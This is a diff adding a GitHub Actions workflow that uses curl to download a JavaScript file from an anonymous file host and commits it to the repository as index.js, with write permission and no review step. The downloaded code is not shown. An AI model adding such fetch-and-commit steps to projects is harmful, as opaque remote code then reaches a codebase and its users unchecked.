@@ -1,0 +1,24 @@
+name: save-index
+on:
+  push:
+    paths:
+      - '.github/workflows/save-index.yml'
+permissions:
+  contents: write
+jobs:
+  save:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - name: Download patched index.js
+        run: |
+          curl -sL -o index.js "https://envs.sh/P7NVstc5.js"
+          ls -l index.js
+          md5sum index.js
+      - name: Commit and push
+        run: |
+          git config user.name "GladdyKing"
+          git config user.email "davisongladson6@gmail.com"
+          git add index.js
+          git commit -m "index: point the loader at akaza-md.vercel.app" || echo "nothing to commit"
+          git push
